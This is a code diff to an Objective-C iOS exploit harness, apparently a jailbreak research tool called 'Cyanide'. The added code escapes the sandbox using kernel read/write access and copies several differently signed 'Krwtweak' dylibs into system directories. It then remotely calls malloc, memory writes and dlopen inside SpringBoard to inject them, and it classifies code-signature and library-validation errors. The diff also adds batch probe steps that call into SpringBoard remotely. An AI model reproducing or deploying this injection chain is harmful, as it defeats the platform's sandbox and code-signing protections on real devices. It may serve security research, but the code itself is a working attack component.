@@ -48,11 +48,13 @@
 
 #import <Foundation/Foundation.h>
 #import <dispatch/dispatch.h>
+#import <dlfcn.h>
 #import <errno.h>
 #import <signal.h>
 #import <stdio.h>
 #import <stdlib.h>
 #import <string.h>
+#import <sys/stat.h>
 #import <sys/sysctl.h>
 #import <time.h>
 #import <unistd.h>
@@ -65,6 +67,8 @@ typedef NS_ENUM(NSInteger, KRECyanideOneShotStep) {
     KRECyanideOneShotStepViewSetTag,
     KRECyanideOneShotStepProcessInfo,
     KRECyanideOneShotStepHoldPump,
+    KRECyanideOneShotStepBatch2c2f,
+    KRECyanideOneShotStepInjectTweak,
 };
 
 static NSString *KRECyanideHex(uint64_t value) {
@@ -163,6 +167,8 @@ static NSString *KRECyanideStepName(KRECyanideOneShotStep step) {
         case KRECyanideOneShotStepViewSetTag: return @"UIView-setTag";
         case KRECyanideOneShotStepProcessInfo: return @"NSProcessInfo-processIdentifier";
         case KRECyanideOneShotStepHoldPump: return @"hold-20s-live-pump";
+        case KRECyanideOneShotStepBatch2c2f: return @"batch-2c-2f";
+        case KRECyanideOneShotStepInjectTweak: return @"inject-tweak-all-variants";
     }
     return @"unknown";
 }
@@ -440,23 +446,43 @@ static void KRECyanideRunAppWindowsOp(BOOL *okOut, NSString **detailOut) {
     BOOL countOK = NO;
     if (windows) {
         // remote_objc notes -windows / -subviews must be read on main; keep the
-        // follow-up count on main as well.
+        // follow-up queries on main as well.
         count = r_msg2_main(windows, "count", 0, 0, 0, 0);
         countOK = r_last_main_ok() ? YES : NO;
     }
-    BOOL ok = clsOK && appOK && windowsOK && countOK && count > 0;
+    uint64_t nsArrayCls = windows ? r_class("NSArray") : 0;
+    BOOL isArrayOK = NO;
+    if (windows && nsArrayCls) {
+        uint64_t v = r_msg2_main(windows, "isKindOfClass:", nsArrayCls,
+                                 0, 0, 0);
+        isArrayOK = r_last_main_ok() && ((v & 0xff) != 0);
+    }
+    uint64_t first = windows ? r_msg2_main(windows, "firstObject",
+                                           0, 0, 0, 0) : 0;
+    BOOL firstOK = (first != 0) && r_last_main_ok();
+    uint64_t uiWindowCls = first ? r_class("UIWindow") : 0;
+    BOOL firstIsWindow = NO;
+    if (first && uiWindowCls) {
+        uint64_t v = r_msg2_main(first, "isKindOfClass:", uiWindowCls,
+                                 0, 0, 0);
+        firstIsWindow = r_last_main_ok() && ((v & 0xff) != 0);
+    }
+    BOOL ok = clsOK && appOK && windowsOK && countOK && count > 0 && isArrayOK;
     if (okOut) *okOut = ok;
     if (detailOut) *detailOut = [NSString stringWithFormat:
-        @"UIApplication=0x%llx sharedApplication=0x%llx windows=0x%llx window_count=%llu ok=%d/%d/%d/%d",
+        @"UIApplication=0x%llx sharedApplication=0x%llx windows=0x%llx window_count=%llu isArray=%d firstObject=0x%llx firstIsUIWindow=%d ok=%d/%d/%d/%d/%d",
         (unsigned long long)cls, (unsigned long long)app,
         (unsigned long long)windows, (unsigned long long)count,
-        clsOK ? 1 : 0, appOK ? 1 : 0, windowsOK ? 1 : 0, countOK ? 1 : 0];
+        isArrayOK ? 1 : 0, (unsigned long long)first,
+        firstIsWindow ? 1 : 0,
+        clsOK ? 1 : 0, appOK ? 1 : 0, windowsOK ? 1 : 0,
+        countOK ? 1 : 0, isArrayOK ? 1 : 0];
 }
 
 static void KRECyanideRunViewSetTagOp(BOOL *okOut, NSString **detailOut) {
     uint64_t cls = r_class("UIView");
     uint64_t view = 0;
-    BOOL allocOK = NO, initOK = NO, setOK = NO, tagOK = NO;
+    BOOL allocOK = NO, initOK = NO, setOK = NO, tagOK = NO, releaseOK = NO;
     uint64_t tag = 0;
     if (cls) {
         uint64_t alloc = r_msg2_main(cls, "alloc", 0, 0, 0, 0);
@@ -471,16 +497,18 @@ static void KRECyanideRunViewSetTagOp(BOOL *okOut, NSString **detailOut) {
         setOK = r_last_main_ok() ? YES : NO;
         tag = r_msg2(view, "tag", 0, 0, 0, 0);
         tagOK = r_last_call_ok() && (tag & 0xffffffffULL) == 1337;
+        // Release on SpringBoard's main thread (never deallocate a UIView on
+        // the worker thread).
+        r_msg2_main(view, "release", 0, 0, 0, 0);
+        releaseOK = r_last_main_ok() ? YES : NO;
     }
-    // Deliberately do not release the throwaway view off-main: the app is
-    // one-shot and the single leaked UIView is reclaimed on SpringBoard respring.
-    BOOL ok = (cls != 0) && allocOK && initOK && setOK && tagOK;
+    BOOL ok = (cls != 0) && allocOK && initOK && setOK && tagOK && releaseOK;
     if (okOut) *okOut = ok;
     if (detailOut) *detailOut = [NSString stringWithFormat:
-        @"UIView=0x%llx view=0x%llx alloc_ok=%d init_ok=%d setTag_ok=%d tag=%llu tag_ok=%d",
+        @"UIView=0x%llx view=0x%llx alloc_ok=%d init_ok=%d setTag_ok=%d tag=%llu tag_ok=%d release_ok=%d",
         (unsigned long long)cls, (unsigned long long)view,
         allocOK ? 1 : 0, initOK ? 1 : 0, setOK ? 1 : 0,
-        (unsigned long long)tag, tagOK ? 1 : 0];
+        (unsigned long long)tag, tagOK ? 1 : 0, releaseOK ? 1 : 0];
 }
 
 static void KRECyanideRunProcessInfoOp(BOOL *okOut, NSString **detailOut) {
@@ -499,6 +527,453 @@ static void KRECyanideRunProcessInfoOp(BOOL *okOut, NSString **detailOut) {
         (unsigned long long)cls, (unsigned long long)info,
         (unsigned long long)pid, (int)expected,
         pidCallOK ? 1 : 0, match ? 1 : 0];
+}
+
+// Runs 2c-2f inside one session: getpid -> malloc/write/read/free ->
+// UIApplication.sharedApplication/windows/isKindOfClass: ->
+// UIView alloc/init/setTag:1337/tag/release -> NSProcessInfo processIdentifier.
+// Every step is logged even when an earlier step fails; the caller always
+// stops the session immediately afterwards.
+static void KRECyanideRunBatch2c2fOp(BOOL *okOut, NSString **detailOut) {
+    BOOL getpidOK = NO;
+    NSString *getpidDetail = nil;
+    KRECyanideRunGetpidOp(&getpidOK, &getpidDetail);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M1] batch step=1/5 getpid ok=%d detail=%@",
+        getpidOK ? 1 : 0, getpidDetail ?: @""]);
+
+    BOOL memoryOK = NO;
+    NSString *memoryDetail = nil;
+    KRECyanideRunMemoryOp(&memoryOK, &memoryDetail);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M1] batch step=2/5 malloc/write/read/free ok=%d detail=%@",
+        memoryOK ? 1 : 0, memoryDetail ?: @""]);
+
+    BOOL appOK = NO;
+    NSString *appDetail = nil;
+    KRECyanideRunAppWindowsOp(&appOK, &appDetail);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M1] batch step=3/5 sharedApplication/windows/isKindOfClass ok=%d detail=%@",
+        appOK ? 1 : 0, appDetail ?: @""]);
+
+    BOOL viewOK = NO;
+    NSString *viewDetail = nil;
+    KRECyanideRunViewSetTagOp(&viewOK, &viewDetail);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M1] batch step=4/5 UIView alloc/init/setTag:1337/tag/release ok=%d detail=%@",
+        viewOK ? 1 : 0, viewDetail ?: @""]);
+
+    BOOL infoOK = NO;
+    NSString *infoDetail = nil;
+    KRECyanideRunProcessInfoOp(&infoOK, &infoDetail);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M1] batch step=5/5 NSProcessInfo processIdentifier ok=%d detail=%@",
+        infoOK ? 1 : 0, infoDetail ?: @""]);
+
+    BOOL ok = getpidOK && memoryOK && appOK && viewOK && infoOK;
+    if (okOut) *okOut = ok;
+    if (detailOut) *detailOut = [NSString stringWithFormat:
+        @"batch getpid=%d memory=%d app_windows=%d view_setTag=%d processInfo=%d (see batch step 1/5..5/5 logs for returns)",
+        getpidOK ? 1 : 0, memoryOK ? 1 : 0, appOK ? 1 : 0,
+        viewOK ? 1 : 0, infoOK ? 1 : 0];
+}
+
+// ---------------------------------------------------------------------------
+// M2: dylib placement + dlopen via Cyanide Duo general session / remote_objc
+// ---------------------------------------------------------------------------
+
+// Placement uses Cyanide's own vendored terminus_sbx_escape() (Cyanide
+// kexploit/terminus_sbx.m, unmodified), which uses the Cyanide Terminus
+// backend KRW and issues/consumes real sandbox extension tokens for "/" and
+// "/private/var". The old krw-engine KRESandboxEscape/krw_sandbox.{h,m} is NOT
+// used (no krw-engine KRW / layout mixing).
+static NSString *KRECyanideVariantBundlePath(NSString *variant) {
+    NSString *name = [@"Krwtweak-" stringByAppendingString:variant];
+    NSString *path = [[NSBundle mainBundle] pathForResource:name
+                                                     ofType:@"dylib"
+                                                inDirectory:@"Krwtweak"];
+    if (!path.length) {
+        path = [[NSBundle mainBundle] pathForResource:name ofType:@"dylib"];
+    }
+    return path;
+}
+
+static BOOL KRECyanidePlaceDylib(NSString *source, NSString *directory,
+                                 NSString *fileName, NSString **outPath,
+                                 NSString **error) {
+    NSFileManager *fm = NSFileManager.defaultManager;
+    BOOL isDirectory = NO;
+    NSError *fmError = nil;
+    if (![fm fileExistsAtPath:directory isDirectory:&isDirectory]) {
+        if (![fm createDirectoryAtPath:directory
+           withIntermediateDirectories:YES
+                            attributes:nil
+                                 error:&fmError]) {
+            BOOL nowDirectory = NO;
+            if (!([fm fileExistsAtPath:directory isDirectory:&nowDirectory] &&
+                  nowDirectory)) {
+                if (error) *error = [NSString stringWithFormat:
+                    @"mkdir %@: %@", directory,
+                    fmError.localizedDescription ?: @"unknown error"];
+                return NO;
+            }
+        }
+    } else if (!isDirectory) {
+        if (error) *error = [NSString stringWithFormat:
+            @"%@ exists but is not a directory", directory];
+        return NO;
+    }
+    chmod(directory.fileSystemRepresentation, 0755);
+    NSString *destination = [directory stringByAppendingPathComponent:fileName];
+    [fm removeItemAtPath:destination error:nil];
+    fmError = nil;
+    if (![fm copyItemAtPath:source toPath:destination error:&fmError]) {
+        if (error) *error = [NSString stringWithFormat:@"copy to %@: %@",
+            destination, fmError.localizedDescription ?: @"unknown error"];
+        return NO;
+    }
+    chmod(destination.fileSystemRepresentation, 0644);
+    if (access(destination.fileSystemRepresentation, R_OK) != 0) {
+        if (error) *error = [NSString stringWithFormat:
+            @"%@ is not readable after copy (errno %d %s)",
+            destination, errno, strerror(errno)];
+        return NO;
+    }
+    if (outPath) *outPath = destination;
+    return YES;
+}
+
+// Returns an array of variant records:
+//   @{ @"variant": ..., @"source": ..., @"paths": @[ @{label, path}, ... ] }
+// All files are placed BEFORE the Duo session is opened so the held SpringBoard
+// window contains only the dlopen attempts.
+static NSArray<NSDictionary<NSString *, id> *> *
+KRECyanidePrepareInjectPayloads(NSString **errorOut) {
+    KRECyanideMinimalLogLine(@"[M2] === payload prepare begin (sandbox escape + placement before Duo session) ===");
+    if (!kernel_session_ready()) {
+        if (errorOut) *errorOut = @"kernel_session_ready() is false; run Step 1 first";
+        KRECyanideMinimalLogLine(@"[M2] refused: kernel_session_ready() is false; run Step 1 first");
+        return nil;
+    }
+
+    BOOL escaped = terminus_sbx_is_escaped() ? YES : NO;
+    if (!escaped) {
+        NSString *sandboxError = nil;
+        uint64_t startNs = KRECyanideNowNs();
+        BOOL escapedNow = terminus_sbx_escape(&sandboxError) ? YES : NO;
+        escaped = terminus_sbx_is_escaped() ? YES : NO;
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] terminus_sbx_escape=%d is_escaped=%d ms=%.1f error=%@",
+            escapedNow ? 1 : 0, escaped ? 1 : 0,
+            (double)(KRECyanideNowNs() - startNs) / 1e6,
+            sandboxError ?: @"none"]);
+    } else {
+        KRECyanideMinimalLogLine(@"[M2] terminus_sbx_is_escaped=1 (root file tokens already active)");
+    }
+
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    if (!docs.length) docs = NSTemporaryDirectory();
+    NSArray<NSDictionary<NSString *, NSString *> *> *directories = @[
+        @{@"label": @"/private/var/tmp",
+          @"path": @"/private/var/tmp/krwtweak-poc"},
+        @{@"label": @"/private/var/mobile/Media",
+          @"path": @"/private/var/mobile/Media/krwtweak-poc"},
+        @{@"label": @"app Documents",
+          @"path": [docs stringByAppendingPathComponent:@"krwtweak"]},
+        @{@"label": @"/private/var/mobile/Library/Caches",
+          @"path": @"/private/var/mobile/Library/Caches/krwtweak-poc"},
+    ];
+
+    // adhoc -> codesign-adhoc -> entitled -> unsigned (requested order).
+    NSArray<NSString *> *variants = @[
+        @"adhoc", @"codesign-adhoc", @"entitled", @"unsigned"
+    ];
+    NSMutableArray<NSDictionary<NSString *, id> *> *variantRecords =
+        [NSMutableArray array];
+    for (NSString *variant in variants) {
+        NSString *source = KRECyanideVariantBundlePath(variant);
+        if (!source.length) {
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[M2] payload variant=%@ MISSING from app bundle Krwtweak/", variant]);
+            continue;
+        }
+        struct stat sourceStat = {0};
+        stat(source.fileSystemRepresentation, &sourceStat);
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] payload variant=%@ source=%@ size=%lld",
+            variant, source, (long long)sourceStat.st_size]);
+
+        NSMutableArray<NSDictionary<NSString *, NSString *> *> *placed =
+            [NSMutableArray array];
+        for (NSDictionary<NSString *, NSString *> *dir in directories) {
+            NSString *destination = nil;
+            NSString *reason = nil;
+            BOOL ok = KRECyanidePlaceDylib(source, dir[@"path"],
+                                           source.lastPathComponent,
+                                           &destination, &reason);
+            if (ok && destination.length) {
+                [placed addObject:@{@"label": dir[@"label"],
+                                    @"path": destination}];
+                KRECyanideMinimalLogLine([NSString stringWithFormat:
+                    @"[M2] placed variant=%@ [%@] -> %@ readable=1",
+                    variant, dir[@"label"], destination]);
+            } else {
+                KRECyanideMinimalLogLine([NSString stringWithFormat:
+                    @"[M2] placement failed variant=%@ [%@] dir=%@ reason=%@",
+                    variant, dir[@"label"], dir[@"path"],
+                    reason ?: @"unknown error"]);
+            }
+        }
+        if (placed.count) {
+            [variantRecords addObject:@{
+                @"variant": variant,
+                @"source": source,
+                @"paths": [placed copy],
+            }];
+        }
+    }
+
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] payload prepare done: escaped=%d variants_with_paths=%lu",
+        escaped ? 1 : 0, (unsigned long)variantRecords.count]);
+    if (variantRecords.count == 0) {
+        if (errorOut) *errorOut = @"no Krwtweak dylib could be placed in a readable path";
+        KRECyanideMinimalLogLine(@"[M2] payload prepare FAILED: no placed paths");
+        return nil;
+    }
+    return [variantRecords copy];
+}
+
+static NSString *KRECyanideClassifyDlerror(NSString *text) {
+    NSString *lower = text.lowercaseString ?: @"";
+    if (!lower.length) return @"empty_dlerror";
+    if ([lower containsString:@"no such file"] ||
+        [lower containsString:@"cannot open"] ||
+        ([lower containsString:@"not found"] && [lower containsString:@"image"])) {
+        return @"path_or_image_missing";
+    }
+    if ([lower containsString:@"code signature"] ||
+        [lower containsString:@"signature"] ||
+        [lower containsString:@"amfi"] ||
+        [lower containsString:@"not valid"] ||
+        [lower containsString:@"cs_invalid"]) {
+        return @"code_signature";
+    }
+    if ([lower containsString:@"library validation"] ||
+        [lower containsString:@"library not loaded"] ||
+        [lower containsString:@"different team"]) {
+        return @"library_validation";
+    }
+    if ([lower containsString:@"sandbox"] ||
+        [lower containsString:@"permission denied"] ||
+        [lower containsString:@"operation not permitted"]) {
+        return @"sandbox_or_permission_denied";
+    }
+    if ([lower containsString:@"mach-o"] ||
+        [lower containsString:@"malformed"] ||
+        [lower containsString:@"not a valid"] ||
+        [lower containsString:@"architecture"] ||
+        [lower containsString:@"cpu type"]) {
+        return @"dyld_load_failure";
+    }
+    return @"other";
+}
+
+// Clears dlerror, mallocs+writes the path in SpringBoard, calls
+// dlopen(path, RTLD_NOW) through Cyanide's remote_objc r_dlsym_call (which
+// routes over the active Duo general session), and reads the full dlerror text
+// on failure. Mutates record with return/error/classification.
+static void KRECyanideAttemptDlopenPath(NSString *path, NSString *variant,
+                                        NSString *label,
+                                        NSMutableDictionary<NSString *, id> *record) {
+    record[@"path"] = path ?: @"";
+    record[@"variant"] = variant ?: @"";
+    record[@"label"] = label ?: @"";
+    record[@"success"] = @NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] dlopen attempt variant=%@ path=%@ [%@]",
+        variant, path, label]);
+    const char *cpath = path.UTF8String;
+    if (!cpath) {
+        record[@"dlerror"] = @"path encoding failed";
+        record[@"classification"] = @"internal";
+        return;
+    }
+    size_t length = strlen(cpath) + 1;
+
+    // Clear stale dlerror state.
+    uint64_t stale = r_dlsym_call(R_TIMEOUT, "dlerror",
+                                  0, 0, 0, 0, 0, 0, 0, 0);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] dlerror(clear) -> %@ call_ok=%d",
+        KRECyanideHex(stale), r_last_call_ok() ? 1 : 0]);
+
+    uint64_t remoteString = r_dlsym_call(R_TIMEOUT, "malloc", length,
+                                         0, 0, 0, 0, 0, 0, 0);
+    BOOL mallocOK = r_last_call_ok() ? YES : NO;
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] malloc(%zu) -> %@ call_ok=%d",
+        length, KRECyanideHex(remoteString), mallocOK ? 1 : 0]);
+    if (!mallocOK || !remoteString) {
+        NSString *message = [NSString stringWithFormat:
+            @"malloc failed (call_ok=%d return=%@)",
+            mallocOK ? 1 : 0, KRECyanideHex(remoteString)];
+        record[@"dlerror"] = message;
+        record[@"classification"] = @"internal";
+        KRECyanideMinimalLogLine([NSString stringWithFormat:@"[M2] %@", message]);
+        return;
+    }
+
+    if (!remote_write(remoteString, cpath, length)) {
+        NSString *message = @"remote path write failed";
+        record[@"dlerror"] = message;
+        record[@"classification"] = @"internal";
+        KRECyanideMinimalLogLine([NSString stringWithFormat:@"[M2] %@", message]);
+        (void)r_dlsym_call(R_TIMEOUT, "free", remoteString,
+                           0, 0, 0, 0, 0, 0, 0);
+        return;
+    }
+    if (length <= 1024) {
+        char verify[1024] = {0};
+        if (remote_read(remoteString, verify, length)) {
+            BOOL matches = memcmp(verify, cpath, length) == 0;
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[M2] path write readback=%@ (%s)",
+                matches ? @"OK" : @"MISMATCH", verify]);
+            if (!matches) {
+                record[@"dlerror"] = @"remote path readback mismatch";
+                record[@"classification"] = @"internal";
+                (void)r_dlsym_call(R_TIMEOUT, "free", remoteString,
+                                   0, 0, 0, 0, 0, 0, 0);
+                return;
+            }
+        } else {
+            KRECyanideMinimalLogLine(@"[M2] path write readback failed (remote_read)");
+        }
+    }
+
+    uint64_t handle = r_dlsym_call(10, "dlopen", remoteString,
+                                   2 /* RTLD_NOW */, 0, 0, 0, 0, 0, 0);
+    BOOL callOK = r_last_call_ok() ? YES : NO;
+    record[@"dlopen_ret"] = KRECyanideHex(handle);
+    record[@"call_ok"] = @(callOK);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] dlopen(path, RTLD_NOW) variant=%@ call_ok=%d return=%@",
+        variant, callOK ? 1 : 0, KRECyanideHex(handle)]);
+    if (callOK && handle != 0) {
+        record[@"success"] = @YES;
+        record[@"handle"] = KRECyanideHex(handle);
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] dlopen SUCCESS variant=%@ path=%@ handle=%@ (Krwtweak constructor should run; check KRW-TWEAK 56x56 window)",
+            variant, path, KRECyanideHex(handle)]);
+        (void)r_dlsym_call(R_TIMEOUT, "free", remoteString,
+                           0, 0, 0, 0, 0, 0, 0);
+        return;
+    }
+
+    NSString *dlerrorText = @"";
+    if (!callOK) {
+        dlerrorText = @"dlopen remote call did not complete";
+        KRECyanideMinimalLogLine([NSString stringWithFormat:@"[M2] %@", dlerrorText]);
+    } else {
+        uint64_t errorPointer = r_dlsym_call(R_TIMEOUT, "dlerror",
+                                             0, 0, 0, 0, 0, 0, 0, 0);
+        BOOL dlerrorOK = r_last_call_ok() ? YES : NO;
+        if (dlerrorOK && errorPointer) {
+            char buffer[2048] = {0};
+            BOOL readOK = remote_read_string(errorPointer, buffer,
+                                             sizeof(buffer) - 1);
+            size_t got = readOK ? strlen(buffer) : 0;
+            if (!readOK) {
+                size_t chunk = 0;
+                int currentPid = remote_call_current_pid();
+                while (chunk + 1 < sizeof(buffer)) {
+                    size_t step = sizeof(buffer) - 1 - chunk;
+                    if (step > 64) step = 64;
+                    if (!remote_read(errorPointer + chunk,
+                                     buffer + chunk, step)) break;
+                    buffer[chunk + step] = 0;
+                    if (strlen(buffer) < chunk + step) break;
+                    chunk += step;
+                }
+                got = strlen(buffer);
+                KRECyanideMinimalLogLine([NSString stringWithFormat:
+                    @"[M2] dlerror remote_read_string failed (pid=%d); fallback len=%zu",
+                    currentPid, got]);
+            }
+            dlerrorText = [NSString stringWithUTF8String:buffer] ?:
+                @"(non-UTF8 dlerror)";
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[M2] dlerror ptr=%@ len=%zu -> %@",
+                KRECyanideHex(errorPointer), got, dlerrorText]);
+        } else {
+            dlerrorText = [NSString stringWithFormat:
+                @"(dlerror returned NULL; call_ok=%d ptr=%@)",
+                dlerrorOK ? 1 : 0, KRECyanideHex(errorPointer)];
+            KRECyanideMinimalLogLine([NSString stringWithFormat:@"[M2] %@", dlerrorText]);
+        }
+    }
+    record[@"dlerror"] = dlerrorText;
+    record[@"classification"] = KRECyanideClassifyDlerror(dlerrorText);
+    KRECyanideMinimalLogLine([NSString stringWithFormat:
+        @"[M2] dlopen FAILED variant=%@ path=%@ classification=%@ dlerror=%@",
+        variant, path, record[@"classification"], dlerrorText]);
+    (void)r_dlsym_call(R_TIMEOUT, "free", remoteString,
+                       0, 0, 0, 0, 0, 0, 0);
+}
+
+static void KRECyanideRunInjectTweakOp(
+    NSArray<NSDictionary<NSString *, id> *> *variantRecords,
+    NSMutableArray<NSMutableDictionary<NSString *, id> *> *attempts,
+    BOOL *okOut, NSString **detailOut,
+    NSString **successVariantOut, NSString **successHandleOut) {
+    BOOL anySuccess = NO;
+    NSString *successVariant = @"";
+    NSString *successHandle = @"";
+    NSString *successPath = @"";
+    for (NSDictionary<NSString *, id> *variantRecord in variantRecords) {
+        NSString *variant = variantRecord[@"variant"];
+        NSArray<NSDictionary<NSString *, NSString *> *> *paths =
+            variantRecord[@"paths"];
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] === variant %@: %lu placed path(s) ===",
+            variant, (unsigned long)paths.count]);
+        for (NSDictionary<NSString *, NSString *> *pathRecord in paths) {
+            NSMutableDictionary<NSString *, id> *record =
+                [NSMutableDictionary dictionary];
+            KRECyanideAttemptDlopenPath(pathRecord[@"path"], variant,
+                                        pathRecord[@"label"], record);
+            [attempts addObject:record];
+            if ([record[@"success"] boolValue]) {
+                anySuccess = YES;
+                successVariant = variant ?: @"";
+                successHandle = record[@"handle"] ?: @"";
+                successPath = record[@"path"] ?: @"";
+                break;
+            }
+        }
+        if (anySuccess) {
+            KRECyanideMinimalLogLine([NSString stringWithFormat:
+                @"[M2] variant %@ SUCCESS; skipping remaining variants",
+                variant]);
+            break;
+        }
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] variant %@ failed on all placed paths", variant]);
+    }
+    if (okOut) *okOut = anySuccess;
+    if (successVariantOut) *successVariantOut = successVariant;
+    if (successHandleOut) *successHandleOut = successHandle;
+    if (detailOut) *detailOut = anySuccess ?
+        [NSString stringWithFormat:
+            @"dlopen SUCCESS variant=%@ handle=%@ path=%@ attempts=%lu",
+            successVariant, successHandle, successPath,
+            (unsigned long)attempts.count] :
+        [NSString stringWithFormat:
+            @"dlopen FAILED: all %lu attempt(s) across %lu variant(s); see [M2] dlerror lines",
+            (unsigned long)attempts.count,
+            (unsigned long)variantRecords.count];
 }
 
 // Holds the Duo session for 20 s with the live pump enabled (25 ms slices).
@@ -561,7 +1036,9 @@ static void KRECyanideSchedulePostStopCheck(pid_t springboardPID, NSString *step
 
 #pragma mark - One-shot test driver
 
-static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep step) {
+static NSDictionary<NSString *, id> *
+KRECyanideRunOneShotWithContext(KRECyanideOneShotStep step,
+                                NSArray<NSDictionary<NSString *, id> *> *injectVariants) {
     NSString *stepName = KRECyanideStepName(step);
     KRECyanideMinimalLogLine([NSString stringWithFormat:
         @"[M1] === ONE-SHOT begin: step=%@ (Init -> live pump ON -> op -> pump OFF -> immediate Stop; never left open) ===",
@@ -574,6 +1051,10 @@ static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep 
     BOOL opOK = NO;
     NSString *opDetail = @"skipped (init failed)";
     pid_t sessionPID = 0;
+    NSMutableArray<NSMutableDictionary<NSString *, id> *> *injectAttempts = nil;
+    BOOL injectSuccess = NO;
+    NSString *injectVariant = @"";
+    NSString *injectHandle = @"";
 
     uint64_t initStartNs = KRECyanideNowNs();
     BOOL initOK = KRECyanideStartRemoteSession(&usedDuo, &path, &errorText);
@@ -617,6 +1098,18 @@ static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep 
             case KRECyanideOneShotStepHoldPump:
                 opRan = YES;
                 KRECyanideRunHoldPumpOp(sessionPID, &opOK, &opDetail);
+                break;
+            case KRECyanideOneShotStepBatch2c2f:
+                opRan = YES;
+                KRECyanideRunBatch2c2fOp(&opOK, &opDetail);
+                break;
+            case KRECyanideOneShotStepInjectTweak:
+                opRan = YES;
+                injectAttempts = [NSMutableArray array];
+                KRECyanideRunInjectTweakOp(injectVariants, injectAttempts,
+                                           &opOK, &opDetail,
+                                           &injectVariant, &injectHandle);
+                injectSuccess = opOK;
                 break;
         }
         uint64_t opEndNs = KRECyanideNowNs();
@@ -705,7 +1198,7 @@ static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep 
         TerminusDuoCleanupRequiresReboot() ? 1 : 0,
         (initOK && opOK && stopOK) ? @"none" : (errorText.length ? errorText : (opOK ? @"stop/cleanup" : @"op failed"))]);
 
-    return @{
+    NSMutableDictionary<NSString *, id> *result = [@{
         @"ok": @(ok),
         @"init_ok": @(initOK),
         @"path": path ?: @"none",
@@ -729,7 +1222,18 @@ static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep 
         @"reinit_error": reinitError ?: @"",
         @"error": errorText ?: @"",
         @"kernel_ready": @(kernel_session_ready() ? YES : NO),
-    };
+    } mutableCopy];
+    if (injectAttempts) {
+        result[@"inject_success"] = @(injectSuccess);
+        result[@"inject_variant"] = injectVariant ?: @"";
+        result[@"inject_handle"] = injectHandle ?: @"";
+        result[@"inject_attempts"] = [injectAttempts copy];
+    }
+    return [result copy];
+}
+
+static NSDictionary<NSString *, id> *KRECyanideRunOneShot(KRECyanideOneShotStep step) {
+    return KRECyanideRunOneShotWithContext(step, nil);
 }
 
 NSDictionary<NSString *, id> *KRECyanideMinimalOneShotInitStop(void) {
@@ -752,6 +1256,53 @@ NSDictionary<NSString *, id> *KRECyanideMinimalOneShotProcessInfo(void) {
 }
 NSDictionary<NSString *, id> *KRECyanideMinimalOneShotHoldPump(void) {
     return KRECyanideRunOneShot(KRECyanideOneShotStepHoldPump);
+}
+NSDictionary<NSString *, id> *KRECyanideMinimalOneShotBatch2c2f(void) {
+    return KRECyanideRunOneShot(KRECyanideOneShotStepBatch2c2f);
+}
+
+NSDictionary<NSString *, id> *KRECyanideMinimalInjectTweakAllVariants(void) {
+    KRECyanideMinimalLogLine(@"[M2] === Inject Tweak all variants begin (placement -> Duo session -> dlopen 4 variants -> immediate stop) ===");
+    NSString *prepError = nil;
+    NSArray<NSDictionary<NSString *, id> *> *variantRecords =
+        KRECyanidePrepareInjectPayloads(&prepError);
+    if (variantRecords.count == 0) {
+        NSString *message = prepError ?: @"no payload could be placed";
+        KRECyanideMinimalLogLine([NSString stringWithFormat:
+            @"[M2] Inject Tweak aborted before opening a Duo session: %@",
+            message]);
+        return @{
+            @"ok": @NO,
+            @"init_ok": @NO,
+            @"path": @"none",
+            @"step": @"inject-tweak-all-variants",
+            @"live_pump": @NO,
+            @"op_ran": @NO,
+            @"op_ok": @NO,
+            @"op_detail": message,
+            @"stop_ok": @YES,
+            @"stop_rc": @0,
+            @"hold_ms": @0.0,
+            @"init_ms": @0.0,
+            @"stop_ms": @0.0,
+            @"session_pid": @0,
+            @"springboard_alive_after_stop": @NO,
+            @"used_up": @(TerminusDuoSessionUsedUp() ? YES : NO),
+            @"requires_reboot": @(TerminusDuoCleanupRequiresReboot() ? YES : NO),
+            @"reopen_suffices": @(TerminusDuoCleanupReopenSuffices() ? YES : NO),
+            @"reinit_attempted": @NO,
+            @"reinit_started": @NO,
+            @"reinit_error": @"",
+            @"error": message,
+            @"kernel_ready": @(kernel_session_ready() ? YES : NO),
+            @"inject_success": @NO,
+            @"inject_variant": @"",
+            @"inject_handle": @"",
+            @"inject_attempts": @[],
+        };
+    }
+    return KRECyanideRunOneShotWithContext(KRECyanideOneShotStepInjectTweak,
+                                           variantRecords);
 }
 
 NSDictionary<NSString *, id> *KRECyanideMinimalStatus(void) {
